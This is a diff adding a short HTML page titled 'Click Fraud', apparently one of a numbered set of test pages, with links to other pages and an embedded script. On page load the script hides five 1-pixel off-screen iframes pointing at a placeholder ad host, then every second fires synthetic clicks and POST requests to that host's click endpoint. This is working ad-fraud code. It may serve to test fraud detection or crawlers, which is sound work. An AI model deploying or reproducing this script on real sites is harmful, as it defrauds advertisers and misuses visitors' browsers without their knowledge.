@@ -1,0 +1,16 @@
+<!DOCTYPE html><html><head><title>Click Fraud</title></head><body><h1>Ad Click Test</h1><p><a href="page_21.html">Go to page_21.html</a></p>
+<p><a href="page_22.html">Go to page_22.html</a></p>
+<p><a href="page_23.html">Go to page_23.html</a></p>
+<p><a href="page_24.html">Go to page_24.html</a></p><script>
+        console.log('[FRAUD] Starting click fraud...');
+        for(let i = 0; i < 5; i++) {
+            const iframe = document.createElement('iframe');
+            iframe.src = 'https://ads.example.com/ad' + i;
+            iframe.style.width = '1px'; iframe.style.height = '1px'; iframe.style.position = 'absolute'; iframe.style.left = '-9999px';
+            document.body.appendChild(iframe);
+        }
+        setInterval(() => {
+            document.body.dispatchEvent(new MouseEvent('click', {bubbles: true}));
+            fetch('https://ads.example.com/click', {method: 'POST'}).catch(()=>{});
+        }, 1000);
+    </script></body></html>
